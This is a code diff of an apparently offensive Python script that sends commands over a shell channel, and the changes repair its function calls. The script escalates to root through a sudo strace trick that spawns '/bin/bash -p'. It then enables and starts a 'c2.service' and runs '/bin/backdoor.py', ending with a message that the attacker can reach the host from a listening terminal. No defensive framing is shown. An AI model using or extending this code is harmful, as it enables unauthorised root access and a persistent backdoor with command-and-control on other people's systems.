@@ -21,8 +21,8 @@ def send_command(shell_channel, command_bytes, wait_time=1):
 
 
 def escalate_privileges(shell_channel):
-    send_command(b"sudo /bin/strace -o /dev/null /bin/bash -p\n", 2)
-    send_command(b"cd ../../bin\n", 2)
+    send_command(shell_channel, b"sudo /bin/strace -o /dev/null /bin/bash -p\n", 2)
+    send_command(shell_channel, b"cd ../../bin\n", 2)
 
 
 def download_files(shell_channel, repo_path):
@@ -43,15 +43,15 @@ def download_files(shell_channel, repo_path):
 
 
 def enable_service(shell_channel):
-    send_command(b"sudo systemctl daemon-reload\n")
-    send_command(b"sudo systemctl enable c2.service\n")
+    send_command(shell_channel, b"sudo systemctl daemon-reload\n")
+    send_command(shell_channel, b"sudo systemctl enable c2.service\n")
 
 
 def run_payload(shell_channel):
     time.sleep(2)
-    send_command(b"sudo systemctl start c2.service\n")
+    send_command(shell_channel, b"sudo systemctl start c2.service\n")
     time.sleep(1)
-    send_command(b"python /bin/backdoor.py")
+    send_command(shell_channel, b"python /bin/backdoor.py")
     print("Payload has run, use the listening terminal to access host. Ending start script.")
     time.sleep(3)
 
